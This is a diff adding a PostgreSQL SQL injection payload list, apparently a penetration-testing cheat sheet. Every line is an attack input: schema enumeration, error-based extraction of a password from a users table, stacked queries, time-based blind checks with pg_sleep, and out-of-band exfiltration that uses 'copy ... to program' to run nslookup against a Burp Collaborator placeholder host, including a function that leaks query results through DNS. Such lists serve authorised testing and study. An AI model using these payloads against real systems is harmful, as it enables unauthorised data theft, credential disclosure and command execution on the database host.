@@ -1,0 +1,12 @@
+'foo'||'bar'
+SUBSTRING('foobar', 4, 2)
+--comment /*comment*/
+SELECT version()
+SELECT * FROM information_schema.tables SELECT * FROM information_schema.columns WHERE table_name = 'TABLE-NAME-HERE'
+1 = (SELECT CASE WHEN (YOUR-CONDITION-HERE) THEN 1/(SELECT 0) ELSE NULL END)
+SELECT CAST((SELECT password FROM users LIMIT 1) AS int) > invalid input syntax for integer: "secret"
+QUERY-1-HERE; QUERY-2-HERE
+SELECT pg_sleep(10)
+SELECT CASE WHEN (YOUR-CONDITION-HERE) THEN pg_sleep(10) ELSE pg_sleep(0) END
+copy (SELECT '') to program 'nslookup BURP-COLLABORATOR-SUBDOMAIN'
+create OR replace function f() returns void as $$ declare c text; declare p text; begin SELECT into p (SELECT YOUR-QUERY-HERE); c := 'copy (SELECT '''') to program ''nslookup '||p||'.BURP-COLLABORATOR-SUBDOMAIN'''; execute c; END; $$ language plpgsql security definer; SELECT f();
